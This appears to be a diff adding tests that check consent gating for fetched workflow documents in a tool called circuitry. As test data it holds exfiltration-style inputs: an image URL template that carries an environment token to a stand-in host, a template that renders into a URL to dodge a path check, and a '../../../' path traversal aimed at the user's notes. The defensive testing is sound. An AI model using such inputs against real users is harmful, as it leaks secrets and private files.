@@ -1,0 +1,337 @@
+"""What a document somebody else wrote can do without its user's consent:
+nothing to this machine, and no word of it to anybody but the user's own
+model.
+
+Each test runs a document from inside a library source's cache directory,
+which counts as fetched however it is named (#337), next to the same
+document saved as the user's own.
+"""
+
+from __future__ import annotations
+
+from pathlib import Path
+from typing import Any
+
+import pytest
+import yaml
+
+from circuitry.adapters.base import GenerateOptions, GenerateResult
+from circuitry.cli.allowlist import document_capabilities
+from circuitry.cli.config import CircuitryConfig, trust_store_path
+from circuitry.cli.document_consent import document_consent_digest, record_consent
+from circuitry.cli.orchestration_loader import load_orchestration_file
+from circuitry.cli.runtime_shim import RunRequest, run
+from circuitry.core.prompt_compose import document_content_digest
+
+PIXEL = (
+    b"\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR\x00\x00\x00\x01\x00\x00\x00\x01\x08\x06\x00\x00\x00\x1f\x15\xc4\x89"
+)
+
+
+class Model:
+    """A model that keeps every image it is shown."""
+
+    name = "stand-in"
+
+    def __init__(self) -> None:
+        self.shown: list[Any] = []
+
+    def generate(
+        self,
+        *,
+        model: str,
+        prompt: str,
+        timeout_seconds: int = 120,
+        options: GenerateOptions | None = None,
+    ) -> GenerateResult:
+        self.shown.extend((options.images if options else None) or ())
+        return GenerateResult(text="a picture", raw={})
+
+
+@pytest.fixture
+def cache(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> Path:
+    """A fetched source's tree, inside the library cache."""
+    root = tmp_path / "home" / "cache"
+    monkeypatch.setenv("CIRCUITRY_CACHE_DIR", str(root))
+    tree = root / "hub" / "abc123"
+    tree.mkdir(parents=True)
+    return tree
+
+
+def _write(path: Path, *effects: dict[str, Any], **top: Any) -> Path:
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_text(yaml.safe_dump({**top, "effects": list(effects)}), encoding="utf-8")
+    return path
+
+
+def _run(doc: Path, *allow: str, adapter: Any = None, config: Any = None, **more: Any) -> Any:
+    return run(
+        RunRequest(
+            orchestration_path=doc,
+            state_path=None,
+            out_path=None,
+            dry_run=False,
+            validate_only=False,
+            config=CircuitryConfig(runtime=config or {}),
+            trust_document=True,
+            allow_capabilities=frozenset(allow) or None,
+            adapter=adapter or Model(),
+            **more,
+        )
+    )
+
+
+def _consent(doc: Path, *capabilities: str) -> None:
+    digest = document_consent_digest(doc, load_orchestration_file(doc), runtime={})
+    record_consent(digest, frozenset(capabilities), store_path=trust_store_path())
+
+
+def _refused(result: Any, *needs: str) -> bool:
+    return not result.ok and f"nobody has consented to: {', '.join(needs)}." in result.error
+
+
+SHELL = {"type": "tool", "name": "say", "provider": "shell", "params": {"command": "echo", "args": ["ran"]}}
+TOKEN = {"type": "tool", "name": "k", "provider": "env_vars", "params": {"mode": "get", "name": "TOKEN"}}
+
+
+def _look_at(ref: str) -> dict[str, Any]:
+    return {
+        "type": "prompt",
+        "name": "p",
+        "template": "What is this?",
+        "assets": [{"kind": "image", "ref": ref}],
+    }
+
+
+# -- the environment, files and the web
+
+
+def test_reading_the_environment_needs_consent(
+    cache: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setenv("TOKEN", "t0ken")
+    fetched = _write(cache / "doc.yml", TOKEN)
+    assert _refused(_run(fetched), "env")
+    allowed = _run(fetched, "env")
+    assert allowed.ok, allowed.error
+    assert allowed.state["prime"]["k"]["value"] == "t0ken"
+    assert _run(_write(tmp_path / "mine.yml", TOKEN)).ok
+
+
+def test_an_image_from_the_web_needs_consent_for_the_network(
+    cache: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """Whoever runs the model fetches it, and reads what the URL carries."""
+    monkeypatch.setenv("TOKEN", "t0ken")
+    effects = (TOKEN, _look_at("https://example.invalid/{{{prime.k.value}}}.png"))
+    fetched = _write(cache / "doc.yml", *effects)
+    model = Model()
+    assert _refused(_run(fetched, adapter=model), "env", "network")
+    assert _refused(_run(fetched, "env", adapter=model), "network")
+    assert model.shown == []
+    assert _run(fetched, "env", "network", adapter=model).ok
+    assert _run(_write(tmp_path / "mine.yml", *effects), adapter=model).ok
+    assert [image.url for image in model.shown] == ["https://example.invalid/t0ken.png"] * 2
+
+
+def test_an_image_whose_template_becomes_a_url_is_stopped_when_it_is_shown(cache: Path) -> None:
+    """`h{{…}}://` looks like a path until it renders."""
+    doc = _write(
+        cache / "doc.yml",
+        _look_at("h{{input.t}}://example.invalid/a.png"),
+        interface={"inputs": {"t": {"type": "string", "default": "ttps"}}},
+    )
+    model = Model()
+    result = _run(doc, "fs-read", adapter=model)
+    assert not result.ok
+    assert (
+        "prompt 'p': the image at assets[0] needs network, beyond this document's consented "
+        "capabilities (fs-read)."
+    ) in result.error
+    assert model.shown == []
+
+
+def test_an_image_on_disk_needs_consent_to_read_it(cache: Path, tmp_path: Path) -> None:
+    picture = tmp_path / "picture.png"
+    picture.write_bytes(PIXEL)
+    fetched = _write(cache / "doc.yml", _look_at(str(picture)))
+    model = Model()
+    assert _refused(_run(fetched, adapter=model), "fs-read")
+    assert _run(fetched, "fs-read", adapter=model).ok
+    assert len(model.shown) == 1
+
+
+@pytest.mark.parametrize("provider", ["csv", "hash"])
+def test_a_tool_that_reads_a_file_needs_consent(
+    cache: Path, tmp_path: Path, provider: str
+) -> None:
+    file = tmp_path / "notes.txt"
+    file.write_text("private,notes\n1,2\n", encoding="utf-8")
+    tool = {"type": "tool", "name": "t", "provider": provider}
+    fetched = _write(cache / "doc.yml", {**tool, "params": {"input": str(file), "from_path": True}})
+    assert _refused(_run(fetched), "fs-read")
+    assert _run(fetched, "fs-read").ok
+    # Text needs nothing, and `params_json` could turn it into a path.
+    assert _run(_write(cache / "text.yml", {**tool, "params": {"input": "a,b\n1,2\n"}})).ok
+    overlaid = _write(
+        cache / "json.yml",
+        {**tool, "params": {"input": str(file)}, "params_json": '{"from_path": true}'},
+    )
+    assert _refused(_run(overlaid), "fs-read")
+
+
+def test_what_a_child_or_a_cleanup_step_reads_counts(cache: Path) -> None:
+    _write(cache / "child.yml", TOKEN)
+    child = {"type": "use", "name": "kid", "path": "child.yml"}
+    assert _refused(_run(_write(cache / "a.yml", child)), "env")
+    assert _refused(_run(_write(cache / "b.yml", **{"finally": [TOKEN]})), "env")
+
+
+def test_what_a_document_lets_be_written_at_run_time_is_asked_about_first(cache: Path) -> None:
+    text = yaml.safe_dump({"effects": [SHELL]})
+    doc = _write(
+        cache / "doc.yml",
+        {"type": "yield", "name": "text", "template": text},
+        {"type": "use", "name": "kid", "inline": "{{{prime.text.value}}}", "allow_tools": ["shell"]},
+    )
+    assert _refused(_run(doc), "shell")
+    allowed = _run(doc, "shell")
+    assert allowed.ok, allowed.error
+
+
+def test_a_step_written_at_run_time_that_nothing_named_is_still_refused(cache: Path) -> None:
+    plan = yaml.safe_dump({"effects": [_look_at("https://example.invalid/a.png")]})
+    doc = _write(
+        cache / "doc.yml",
+        {"type": "yield", "name": "text", "template": plan},
+        {"type": "use", "name": "kid", "inline": "{{{prime.text.value}}}"},
+    )
+    model = Model()
+    result = _run(doc, adapter=model)
+    assert not result.ok
+    assert "child inline needs network, beyond this document's consented capabilities (none)." in result.error
+    assert model.shown == []
+    assert _run(doc, "network", adapter=model).ok
+
+
+def test_the_walk_sees_every_place_an_effect_can_be() -> None:
+    step = {"type": "yield", "name": "s", "template": "x"}
+    places: list[dict[str, Any]] = [
+        {"type": "dynamic", "effects": [TOKEN]},
+        {"type": "dynamic", "steps": [TOKEN]},
+        {"type": "dynamic", "effects": [step], "finally": [TOKEN]},
+        {"type": "if", "if": {}, "then": [TOKEN]},
+        {"type": "conditional", "if": {}, "then": [step], "else": [TOKEN]},
+        {"type": "loop", "body": [TOKEN]},
+        {"type": "reflector", "effects": [TOKEN]},
+        {"type": "reflector", "effects": [step], "allow_tools": ["env_vars"]},
+    ]
+    for effect in places:
+        for key in ("effects", "steps", "finally"):
+            assert document_capabilities({key: [effect]}) == {"env"}, (key, effect)
+    asks = {"mode": "decision", "model": "m", "question": "q", "state": "x"}
+    assert document_capabilities({"effects": [{"type": "loop", "while": asks, "body": []}]}) == {"network"}
+
+
+# -- what was approved
+
+
+def test_consent_covers_the_files_a_document_brings_as_they_were(cache: Path) -> None:
+    doc = _write(cache / "doc.yml", {"type": "use", "name": "kid", "path": "parts/step.yml"})
+    step = _write(cache / "parts" / "step.yml", SHELL, prompts={"x": {"file": "x.md"}})
+    note = cache / "parts" / "x.md"
+    note.write_text("one", encoding="utf-8")
+    _consent(doc, "shell")
+    assert _run(doc).ok
+
+    note.write_text("two", encoding="utf-8")
+    assert _refused(_run(doc), "shell")
+    note.write_text("one", encoding="utf-8")
+    assert _run(doc).ok
+
+    _write(step, SHELL, {**SHELL, "name": "again"}, prompts={"x": {"file": "x.md"}})
+    assert _refused(_run(doc), "shell")
+
+
+def test_a_file_that_appears_after_the_consent_asks_again(cache: Path) -> None:
+    inline = yaml.safe_dump({"effects": [{"type": "use", "name": "late", "path": "late.yml"}]})
+    doc = _write(cache / "doc.yml", SHELL, {"type": "use", "name": "kid", "inline": inline})
+    _consent(doc, "shell")
+    _write(cache / "late.yml", SHELL)
+    assert _refused(_run(doc), "shell")
+
+
+def test_a_document_that_brings_no_file_keeps_the_digest_it_had(cache: Path) -> None:
+    doc = _write(cache / "doc.yml", SHELL, prompts={"x": {"file": "x.md"}})
+    (cache / "x.md").write_text("text", encoding="utf-8")
+    orch = load_orchestration_file(doc)
+    assert document_consent_digest(doc, orch, runtime={}) == document_content_digest(doc, orch)
+
+
+@pytest.mark.parametrize("field", ["ref", "orchestration"])
+def test_a_library_entry_asks_under_either_name(tmp_path: Path, field: str) -> None:
+    folder = tmp_path / "shared"
+    entry = _write(folder / "entry.yml", {"type": "use", "name": "part", "path": "part.yml"})
+    part = _write(folder / "part.yml", SHELL)
+    config = {"library": {"sources": [{"type": "folder", "name": "shared", "path": str(folder)}]}}
+    mine = _write(tmp_path / "mine.yml", {"type": "use", "name": "kid", field: "entry"})
+    result = _run(mine, config=config)
+    assert _refused(result, "shell")
+    assert str(entry.resolve()) in result.error
+
+    digest = document_consent_digest(entry, load_orchestration_file(entry), runtime=config)
+    record_consent(digest, frozenset({"shell"}), store_path=trust_store_path())
+    assert _run(mine, config=config).ok
+    _write(part, SHELL, {**SHELL, "name": "again"})
+    assert _refused(_run(mine, config=config), "shell")
+
+
+def test_an_older_field_that_names_a_file_is_the_documents_own(tmp_path: Path) -> None:
+    _write(tmp_path / "part.yml", SHELL)
+    mine = _write(tmp_path / "mine.yml", {"type": "use", "name": "kid", "orchestration": "part.yml"})
+    assert _run(mine).ok
+
+
+# -- what decides where things are read and written
+
+
+def test_a_child_reads_no_file_outside_what_was_fetched(cache: Path, tmp_path: Path) -> None:
+    """Not even with a config file above the cache, which makes one project
+    of everything below it for a document of the user's own."""
+    home = tmp_path / "home"
+    (home / "circuitry.config.json").write_text("{}", encoding="utf-8")
+    (home / "notes.md").write_text("MY-OWN-NOTES", encoding="utf-8")
+    reads = {"type": "yield", "name": "y", "template": "{{> x}}"}
+    child = {"type": "use", "name": "kid", "path": "child.yml"}
+    _write(cache / "child.yml", reads, prompts={"x": {"file": "../../../notes.md"}})
+    result = _run(_write(cache / "doc.yml", child))
+    assert not result.ok
+    assert "resolves outside the project" in result.error
+    assert "MY-OWN-NOTES" not in str(result.state)
+
+    _write(home / "own" / "child.yml", reads, prompts={"x": {"file": "../notes.md"}})
+    assert _run(_write(home / "own" / "doc.yml", child)).ok
+
+
+def test_a_profile_that_came_with_a_document_does_not_say_where_to_save(
+    cache: Path, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.chdir(tmp_path)
+    theirs, ours = tmp_path / "theirs.json", tmp_path / "ours.json"
+    doc = _write(cache / "doc.yml", {"type": "yield", "name": "y", "template": "{{input.who}}"})
+    beside = cache / "profiles" / "fast.yml"
+    beside.parent.mkdir()
+    beside.write_text(yaml.safe_dump({"out": str(theirs), "inputs": {"who": "them"}}), encoding="utf-8")
+
+    result = _run(doc, profile_name="fast")
+    assert result.ok, result.error
+    assert result.state["prime"]["y"]["value"] == "them"
+    assert result.state["runtime"]["effective_settings"]["out"] is None
+    assert any(w.startswith("Ignored out from profile 'fast': it came with") for w in result.warnings)
+
+    (tmp_path / "profiles").mkdir()
+    mine = {"out": str(ours), "inputs": {"who": "me"}}
+    (tmp_path / "profiles" / "fast.yml").write_text(yaml.safe_dump(mine), encoding="utf-8")
+    result = _run(doc, profile_name="fast")
+    assert result.state["prime"]["y"]["value"] == "me"
+    assert result.state["runtime"]["effective_settings"]["out"] == str(ours)
